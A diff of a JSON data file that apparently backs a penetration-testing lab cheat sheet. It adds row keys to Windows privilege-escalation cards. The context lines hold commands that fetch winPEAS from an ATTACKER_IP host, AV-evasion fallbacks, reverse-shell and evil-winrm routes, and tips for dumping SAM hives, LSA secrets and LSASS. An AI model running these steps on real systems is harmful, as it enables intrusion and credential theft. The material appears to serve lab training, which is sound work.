@@ -17677,7 +17677,8 @@
    {
     "cmd": "cmd /c \"echo %TEMP%\"",
     "explanation": "Your own Temp folder - always writable for the logged-in user. Note the real path: READ needs it for the evil-winrm download",
-    "section": "FOLDER"
+    "section": "FOLDER",
+    "rowKey": "w0"
    },
    {
     "cmd": "",
@@ -17685,7 +17686,8 @@
     "section": "TRANSFER",
     "route": "RDP",
     "env": "kali",
-    "step": true
+    "step": true,
+    "rowKey": "w1"
    },
    {
     "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
@@ -17694,13 +17696,15 @@
     "route": "RDP",
     "env": "kali",
     "fallback": true,
-    "useWhen": "Remmina is not set up"
+    "useWhen": "Remmina is not set up",
+    "rowKey": "w2"
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe\"",
     "explanation": "RDP: winPEAS from the shared drive into your own Temp",
     "section": "TRANSFER",
-    "route": "RDP"
+    "route": "RDP",
+    "rowKey": "w3"
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe %TEMP%\\wp.exe\"",
@@ -17708,7 +17712,8 @@
     "section": "TRANSFER",
     "route": "RDP",
     "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
+    "rowKey": "w4"
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe %TEMP%\\wp.exe\"",
@@ -17717,7 +17722,8 @@
     "route": [
      "cmd (rev shell)",
      "PowerShell (evil-winrm)"
-    ]
+    ],
+    "rowKey": "w5"
    },
    {
     "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/winPEASx64.exe -o %TEMP%\\wp.exe\"",
@@ -17728,7 +17734,8 @@
      "PowerShell (evil-winrm)"
     ],
     "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "rowKey": "w6"
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile %TEMP%\\wp.exe\"",
@@ -17739,7 +17746,8 @@
      "PowerShell (evil-winrm)"
     ],
     "fallback": true,
-    "useWhen": "curl is missing too (older than Windows 10)"
+    "useWhen": "curl is missing too (older than Windows 10)",
+    "rowKey": "w7"
    },
    {
     "cmd": "upload /home/mark/evil/winPEASx64.exe C:/Users/<USER>/AppData/Local/Temp/wp.exe",
@@ -17747,26 +17755,30 @@
     "section": "TRANSFER",
     "route": "PowerShell (evil-winrm)",
     "fallback": true,
-    "useWhen": "the box cannot reach Kali on 8081 (egress filtered)"
+    "useWhen": "the box cannot reach Kali on 8081 (egress filtered)",
+    "rowKey": "w8"
    },
    {
     "cmd": "cmd /c \"if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)\"",
     "explanation": "winPEAS is there? MISSING right after a download that reported success = AV deleted it",
-    "section": "CHECK"
+    "section": "CHECK",
+    "rowKey": "w9"
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/winPEAS.bat %TEMP%\\winPEAS.bat\"",
     "explanation": "The batch version of winPEAS - rarely flagged, fewer checks",
     "section": "CHECK",
     "fallback": true,
-    "useWhen": "MISSING after a successful download = AV. Try the .bat"
+    "useWhen": "MISSING after a successful download = AV. Try the .bat",
+    "rowKey": "w10"
    },
    {
     "cmd": "cmd /c \"%TEMP%\\winPEAS.bat > %TEMP%\\wp.txt 2>&1\"",
     "explanation": "Run the .bat into the same wp.txt",
     "section": "CHECK",
     "fallback": true,
-    "useWhen": "MISSING after a successful download = AV. Try the .bat"
+    "useWhen": "MISSING after a successful download = AV. Try the .bat",
+    "rowKey": "w11"
    },
    {
     "cmd": "Invoke-Binary /home/mark/evil/winPEASx64.exe",
@@ -17774,7 +17786,8 @@
     "section": "CHECK",
     "route": "PowerShell (evil-winrm)",
     "fallback": true,
-    "useWhen": "AV ate the file and you are on evil-winrm"
+    "useWhen": "AV ate the file and you are on evil-winrm",
+    "rowKey": "w12"
    },
    {
     "cmd": "cmd /c \"%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
@@ -17783,13 +17796,15 @@
     "route": [
      "PowerShell (evil-winrm)",
      "RDP"
-    ]
+    ],
+    "rowKey": "w13"
    },
    {
     "cmd": "powershell -NoProfile -Command \"$p = Start-Process -FilePath (Join-Path $env:TEMP 'wp.exe') -RedirectStandardOutput (Join-Path $env:TEMP 'wp.txt') -RedirectStandardError (Join-Path $env:TEMP 'wp.err') -PassThru; $p.Id\"",
     "explanation": "cmd reverse shell: start winPEAS separately so the prompt returns immediately. The printed PID identifies this run. Output goes to wp.txt and errors to wp.err.",
     "section": "RUN",
-    "route": "cmd (rev shell)"
+    "route": "cmd (rev shell)",
+    "rowKey": "w14"
    },
    {
     "cmd": "cmd /c \"start /b %TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1\"",
@@ -17797,7 +17812,8 @@
     "section": "RUN",
     "route": "cmd (rev shell)",
     "fallback": true,
-    "useWhen": "PowerShell cannot start the separate process"
+    "useWhen": "PowerShell cannot start the separate process",
+    "rowKey": "w15"
    },
    {
     "cmd": "cmd /c \"%TEMP%\\wp.exe fast > %TEMP%\\wp.txt 2>&1\"",
@@ -17808,35 +17824,41 @@
     "route": [
      "PowerShell (evil-winrm)",
      "RDP"
-    ]
+    ],
+    "rowKey": "w16"
    },
    {
     "cmd": "tasklist /FI \"IMAGENAME eq wp.exe\"",
     "explanation": "Check whether winPEAS is still running. Run from a second session on the same host if the current prompt is busy.",
-    "section": "RUN"
+    "section": "RUN",
+    "rowKey": "w17"
    },
    {
     "cmd": "cmd /c \"taskkill /F /IM wp.exe\"",
     "explanation": "STOP a running winPEAS scan from a second session on the same host. The output already written to wp.txt remains available.",
-    "section": "RUN"
+    "section": "RUN",
+    "rowKey": "w18"
    },
    {
     "cmd": "download C:/Users/<USER>/AppData/Local/Temp/wp.txt wp.txt",
     "explanation": "Path = what FOLDER printed, forward slashes (backslashes break evil-winrm). Lands in the folder you launched evil-winrm from",
     "section": "READ",
-    "route": "PowerShell (evil-winrm)"
+    "route": "PowerShell (evil-winrm)",
+    "rowKey": "w20"
    },
    {
     "cmd": "cmd /c \"copy %TEMP%\\wp.txt \\\\tsclient\\evil\\wp.txt\"",
     "explanation": "RDP: straight into ~/evil on Kali",
     "section": "READ",
-    "route": "RDP"
+    "route": "RDP",
+    "rowKey": "w21"
    },
    {
     "cmd": "peasread wp.txt; xdg-open wp.html",
     "explanation": "[KALI, in ~/evil] START HERE lists the quick wins, THEN CHECK THESE the leads that need one check, each with the commands to paste; CVE version matches last. The HTML report opens with copy buttons and a tick box per lead",
     "section": "READ",
-    "env": "kali"
+    "env": "kali",
+    "rowKey": "w22"
    },
    {
     "cmd": "",
@@ -17848,41 +17870,47 @@
       "PowerUp & Seatbelt"
      ]
     ],
-    "section": "READ"
+    "section": "READ",
+    "rowKey": "w23"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable\\\" /c:\\\"password\\\" /c:\\\"cmdkey\\\"\"",
     "explanation": "Quick grep for the leads on the box before pulling the file back",
     "section": "READ",
     "fallback": true,
-    "useWhen": "you want the raw findstr instead of peasread"
+    "useWhen": "you want the raw findstr instead of peasread",
+    "rowKey": "w19"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"SeImpersonate\\\" /c:\\\"SeAssignPrimary\\\" /c:\\\"SeBackup\\\" /c:\\\"SeRestore\\\" /c:\\\"SeDebug\\\" /c:\\\"SeLoadDriver\\\"\"",
     "explanation": "Token privileges first - the fastest wins. SeImpersonate / SeAssignPrimary -> Potatoes. SeBackup / SeRestore -> SeBackup exploitation. SeDebug -> LSASS. SeLoadDriver -> driver card",
     "section": "READ",
-    "fallback": true
+    "fallback": true,
+    "rowKey": "w24"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"AlwaysInstallElevated\\\" /c:\\\"Unquoted\\\" /c:\\\"Modifiable Services\\\" /c:\\\"File Permissions\\\"\"",
     "explanation": "Misconfigurations: AlwaysInstallElevated (only real if BOTH hives == 1), unquoted service path with a writable dir, modifiable service binary or config",
     "section": "READ",
     "fallback": true,
-    "useWhen": "you want the raw findstr instead of peasread"
+    "useWhen": "you want the raw findstr instead of peasread",
+    "rowKey": "w25"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"password\\\" /c:\\\"cmdkey\\\" /c:\\\"DefaultPassword\\\" /c:\\\"autologon\\\" /c:\\\"PSReadline\\\"\"",
     "explanation": "Credentials: autologon, Credential Manager, PowerShell history, config files. A credential beats an exploit - quieter and it usually reuses",
     "section": "READ",
     "fallback": true,
-    "useWhen": "you want the raw findstr instead of peasread"
+    "useWhen": "you want the raw findstr instead of peasread",
+    "rowKey": "w26"
    },
    {
     "cmd": "cmd /c \"type %TEMP%\\wp.txt | findstr /i /c:\\\"127.0.0.1\\\" /c:\\\"0.0.0.0\\\" /c:\\\"Scheduled\\\" /c:\\\"Installed\\\"\"",
     "explanation": "Internal listeners (localhost-only services your scan never saw), scheduled tasks and installed software",
     "section": "READ",
     "fallback": true,
-    "useWhen": "anything in the first three passes was worth following up"
+    "useWhen": "anything in the first three passes was worth following up",
+    "rowKey": "w27"
    },
    {
     "cmd": "",
@@ -17896,7 +17924,8 @@
      ]
     ],
     "sample": "SeImpersonatePrivilege: SE_PRIVILEGE_ENABLED_BY_DEFAULT, SE_PRIVILEGE_ENABLED",
-    "sampleNote": "Token-manipulation context also lists what is not present (SeDebug, SeAssignPrimary, SeTcb). Either SeImpersonate or SeAssignPrimary is enough for a Potato."
+    "sampleNote": "Token-manipulation context also lists what is not present (SeDebug, SeAssignPrimary, SeTcb). Either SeImpersonate or SeAssignPrimary is enough for a Potato.",
+    "rowKey": "w28"
    },
    {
     "cmd": "",
@@ -17910,7 +17939,8 @@
      ]
     ],
     "sample": "SeBackupPrivilege: SE_PRIVILEGE_ENABLED\nSeRestorePrivilege: not present",
-    "sampleNote": "Backup alone is enough: save the SAM and SYSTEM hives from the box, then secretsdump them on Kali."
+    "sampleNote": "Backup alone is enough: save the SAM and SYSTEM hives from the box, then secretsdump them on Kali.",
+    "rowKey": "w29"
    },
    {
     "cmd": "",
@@ -17924,7 +17954,8 @@
      ]
     ],
     "sample": "HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer AlwaysInstallElevated(REG_DWORD) = 1\nHKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer AlwaysInstallElevated(REG_DWORD) = 1\nThe two-policy AlwaysInstallElevated condition is not confirmed.",
-    "sampleNote": "Only exploitable when BOTH hives are 1. First two lines = exploitable (install an MSI payload). Third line is what MS01 actually said - not exploitable. One hive alone is a winPEAS yellow, not a privesc."
+    "sampleNote": "Only exploitable when BOTH hives are 1. First two lines = exploitable (install an MSI payload). Third line is what MS01 actually said - not exploitable. One hive alone is a winPEAS yellow, not a privesc.",
+    "rowKey": "w30"
    },
    {
     "cmd": "",
@@ -17938,7 +17969,8 @@
      ]
     ],
     "sample": "C:\\Program Files\\Something Group\\myservice.exe  (Auto)\n    icacls \"C:\\Program Files\\Something Group\": (M) BUILTIN\\Users",
-    "sampleNote": "Stock VMware Tools / Microsoft Edge unquoted paths are false positives - not exploitable unless YOUR user can write to one of the intermediate directories. Check icacls on each path segment."
+    "sampleNote": "Stock VMware Tools / Microsoft Edge unquoted paths are false positives - not exploitable unless YOUR user can write to one of the intermediate directories. Check icacls on each path segment.",
+    "rowKey": "w31"
    },
    {
     "cmd": "",
@@ -17952,7 +17984,8 @@
      ]
     ],
     "sample": "svc_xyz  C:\\Program Files\\Vendor\\svc_xyz.exe  (Auto)\n    icacls \"C:\\Program Files\\Vendor\\svc_xyz.exe\": (M) NT AUTHORITY\\Authenticated Users",
-    "sampleNote": "What matters: (M) or (F) for Users or Authenticated Users, not Administrators. Modifiable binary OR modifiable service config - either is a win."
+    "sampleNote": "What matters: (M) or (F) for Users or Authenticated Users, not Administrators. Modifiable binary OR modifiable service config - either is a win.",
+    "rowKey": "w32"
    },
    {
     "cmd": "",
@@ -17970,7 +18003,8 @@
      ]
     ],
     "sample": "TaskName: \\Microsoft\\Windows\\SyncCenter\\PasswordSync\n  Run As User: NT AUTHORITY\\SYSTEM\n  Task To Run: C:\\Scripts\\sync.bat",
-    "sampleNote": "Check icacls on BOTH the script and its parent folder - (W)/(M) on either lets you overwrite the target or drop a replacement."
+    "sampleNote": "Check icacls on BOTH the script and its parent folder - (W)/(M) on either lets you overwrite the target or drop a replacement.",
+    "rowKey": "w33"
    },
    {
     "cmd": "",
@@ -17984,7 +18018,8 @@
      ]
     ],
     "sample": "AutoAdminLogon=1 with no readable plaintext password; possible LSA-backed autologon storage (unverified, no secret read)\nHistory may retain credential-bearing commands; no command text or password is printed",
-    "sampleNote": "'redacted = a lead, check it by hand'. winPEAS tells you a secret is there, not what it is. For AutoLogon: dump LSA secrets (DefaultPassword). For history: read the PSReadline file."
+    "sampleNote": "'redacted = a lead, check it by hand'. winPEAS tells you a secret is there, not what it is. For AutoLogon: dump LSA secrets (DefaultPassword). For history: read the PSReadline file.",
+    "rowKey": "w34"
    },
    {
     "cmd": "",
@@ -17998,7 +18033,8 @@
      ]
     ],
     "sample": "TCP    0.0.0.0:445       0.0.0.0:0    LISTENING    4\nTCP    127.0.0.1:5985    0.0.0.0:0    LISTENING    4\nTCP    127.0.0.1:1433    0.0.0.0:0    LISTENING    1428",
-    "sampleNote": "The 127.0.0.1-only ports did not show up on your port scan - that is the whole reason this finding matters. Chisel / plink / ssh -L reaches them."
+    "sampleNote": "The 127.0.0.1-only ports did not show up on your port scan - that is the whole reason this finding matters. Chisel / plink / ssh -L reaches them.",
+    "rowKey": "w35"
    },
    {
     "cmd": "",
@@ -18012,7 +18048,8 @@
      ]
     ],
     "sample": "[System Information]\nOS Name:        Microsoft Windows 10 Enterprise\nOS Version:     10.0.19041 N/A Build 19041\n[Installed Hotfixes]: 3 installed",
-    "sampleNote": "Old build and few hotfixes is a lead, not a conclusion. A wrong kernel exploit costs a revert - match the build to a known CVE with wesng, nothing else."
+    "sampleNote": "Old build and few hotfixes is a lead, not a conclusion. A wrong kernel exploit costs a revert - match the build to a known CVE with wesng, nothing else.",
+    "rowKey": "w36"
    },
    {
     "cmd": "",
@@ -18026,7 +18063,8 @@
      ]
     ],
     "sample": "AbuseFunction: Write-ServiceBinary -Name svc_xyz -Path <HijackPath>",
-    "sampleNote": "PowerUp prints an AbuseFunction line for each finding - it is the exact one-liner that exploits it. Seatbelt: look for KeePass files, PuTTY/WinSCP sessions, PSReadline history, RDP-saved creds."
+    "sampleNote": "PowerUp prints an AbuseFunction line for each finding - it is the exact one-liner that exploits it. Seatbelt: look for KeePass files, PuTTY/WinSCP sessions, PSReadline history, RDP-saved creds.",
+    "rowKey": "w37"
    }
   ],
   "seeAlso": [
@@ -20712,7 +20750,7 @@
   "priority": 4,
   "seeAlso": null,
   "evidenceOnly": true,
-  "note": "If the member server already accepted the account, record that host and service and mark this card complete. Direct DC authentication remains unverified. A member login supplies no evidence about DC services or BloodHound collection."
+  "note": "If a member server accepted the account, record the account scope, host and service and mark this card complete. Track administrative rights and DC authentication separately. If the service reports STATUS_ACCOUNT_DISABLED, record that status and stop retrying the account."
  },
  {
   "id": "v4-ad-05-hosts",
